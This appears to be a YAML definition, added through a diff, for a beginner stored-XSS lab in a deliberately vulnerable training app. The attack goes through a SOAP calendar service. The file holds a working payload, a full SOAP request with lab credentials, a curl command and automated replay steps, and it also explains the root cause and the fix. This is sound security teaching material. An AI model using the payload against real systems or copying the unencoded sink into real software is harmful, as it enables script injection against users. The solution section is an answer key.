@@ -1,0 +1,155 @@
+id: soap-event-subject
+order: 42
+title: Stored XSS in a calendar event published over SOAP
+category: soap-api
+technique: stored
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/CalendarSync
+  docs: /soap/CalendarSync?wsdl
+difficulty: beginner
+summary: The Calendar shows events published by desktop calendar connectors through the CalendarSync SOAP service.
+description: |
+  NexaConnect has no form for meetings: the **Calendar** shows what the desktop calendar connectors and the room
+  panels publish through **CalendarSync**, a SOAP service. Read its WSDL, build a `PublishEvent` request, sign it
+  with your account and publish an event of your own.
+
+  Make script run when **Priya Shah** opens the Calendar.
+application:
+  feature: Calendar (events from CalendarSync)
+  route: /calendar
+  method: POST /soap/CalendarSync PublishEvent (store) → GET /calendar (render)
+vulnerable_input:
+  source: SOAP request body, PublishEvent/Event
+  name: Subject
+output_context: HTML element content (event title on the Calendar)
+sink: subjectHtml() in routes/calendar.js, printed with <%- %> in views/calendar.ejs
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-80
+      name: Improper Neutralization of Script-Related HTML Tags in a Web Page (Basic XSS)
+learning_objectives:
+  - Turn a WSDL into a SOAP request (envelope, operation element and namespace, SOAPAction header).
+  - Authenticate with a WS-Security UsernameToken.
+  - Encode markup for XML (&lt; &gt;) so that it arrives as text.
+prerequisites:
+  - Completed "Stored XSS in project comments".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views /calendar.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/calendar$
+  victim_steps:
+    - login: victim
+    - goto: /calendar
+    - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-event-subject). Published events are removed.
+  control_api: 'POST /control/activate {"labId": "soap-event-subject", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/routes/calendar.js
+  region: lab:soap-event-subject
+  vulnerable: subjectHtml() returns the synced subject unencoded, because events "come from connectors, not people".
+  secure: subjectHtml() HTML-encodes the subject.
+  secure_reference: services/app/src/routes/calendar.js (#region lab:soap-event-subject, secure branch)
+  data_flow:
+    - 'Source: POST /soap/CalendarSync, PublishEvent/Event/Subject (XML text; &lt; decodes to <)'
+    - 'Storage: calendar_events.subject'
+    - 'Transfer: GET /calendar → subjectHtml(e.subject)'
+    - 'Sink: <div class="list-title"><%- e.subjectHtml %></div>'
+  root_cause: >-
+    Data from an integration was treated as trusted. Anyone with an account can call the integration, so its
+    data is user input.
+  remediation: >-
+    Encode at output whatever the source: integration, API or form. Treat every SOAP field as untrusted text.
+hints:
+  - Open /soap/CalendarSync?wsdl. Which operation adds an event, and what does an Event contain?
+  - The service page shows a sample request for each operation. How do you sign in?
+  - Markup inside an XML element has to be written as &lt; and &gt; to stay text.
+solution:
+  payload: '&lt;img src=x onerror=alert(document.domain)&gt;'
+  walkthrough: |
+    1. `/soap/CalendarSync?op=PublishEvent` shows sample SOAP 1.1 and 1.2 requests, with a WS-Security header
+       carrying a UsernameToken (your account name and password).
+    2. Publish an event whose subject is markup, written as XML text:
+       ```http
+       POST /soap/CalendarSync HTTP/1.1
+       Host: localhost:8280
+       Content-Type: text/xml; charset=utf-8
+       SOAPAction: "urn:halcyon-logistics:calendar-sync:v2/PublishEvent"
+
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header>
+           <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+             <wsse:UsernameToken>
+               <wsse:Username>alex.rivera</wsse:Username>
+               <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+             </wsse:UsernameToken>
+           </wsse:Security>
+         </soap:Header>
+         <soap:Body>
+           <PublishEvent xmlns="urn:halcyon-logistics:calendar-sync:v2">
+             <Event>
+               <Uid>nc-cal-9001</Uid>
+               <Subject>&lt;img src=x onerror=alert(document.domain)&gt;</Subject>
+               <StartsAt>2026-12-16T09:00:00Z</StartsAt>
+               <EndsAt>2026-12-16T09:30:00Z</EndsAt>
+               <Location>Lisbon studio</Location>
+             </Event>
+           </PublishEvent>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       Send it from **Developers → API console** (method POST, the path, the headers and the body), or save the body to a file and use `curl -X POST http://localhost:8280/soap/CalendarSync -H "Content-Type: …" -H "SOAPAction: …" --data-binary @body.xml`.
+    3. The answer is `PublishEventResponse` with an `EventId`. Open **Calendar**: the alert fires.
+    4. Run the victim simulation: Priya opens the Calendar.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /developers/console
+    - select:
+        selector: '#console-method'
+        value: POST
+    - fill:
+        selector: '#console-url'
+        value: /soap/CalendarSync
+    - fill:
+        selector: '#console-headers'
+        value: |-
+          Content-Type: text/xml; charset=utf-8
+          SOAPAction: "urn:halcyon-logistics:calendar-sync:v2/PublishEvent"
+    - fill:
+        selector: '#console-body'
+        value: |-
+          <?xml version="1.0" encoding="utf-8"?>
+          <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+            <soap:Header>
+              <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+                <wsse:UsernameToken>
+                  <wsse:Username>alex.rivera</wsse:Username>
+                  <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+                </wsse:UsernameToken>
+              </wsse:Security>
+            </soap:Header>
+            <soap:Body>
+              <PublishEvent xmlns="urn:halcyon-logistics:calendar-sync:v2">
+                <Event>
+                  <Uid>nc-cal-9001</Uid>
+                  <Subject>&lt;img src=x onerror=alert(document.domain)&gt;</Subject>
+                  <StartsAt>2026-12-16T09:00:00Z</StartsAt>
+                  <EndsAt>2026-12-16T09:30:00Z</EndsAt>
+                  <Location>Lisbon studio</Location>
+                </Event>
+              </PublishEvent>
+            </soap:Body>
+          </soap:Envelope>
+    - click: '#console-send'
+    - waitFor: '#console-response[data-done="1"]'
